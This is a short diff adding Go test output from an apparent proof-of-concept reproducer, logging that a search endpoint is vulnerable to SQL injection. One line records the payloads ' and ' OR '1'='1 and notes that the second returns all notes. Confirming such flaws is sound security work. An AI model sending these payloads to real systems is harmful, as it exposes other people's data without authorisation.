@@ -1,0 +1,5 @@
+=== RUN   TestSQLInjectionSearch
+    probe_test.go:45: SQLi confirmed: ' -> HTTP 500 SQL error; ' OR '1'='1 -> all notes returned
+--- PASS: TestSQLInjectionSearch (0.00s)
+PASS
+ok  	reproducer/poc	0.005s
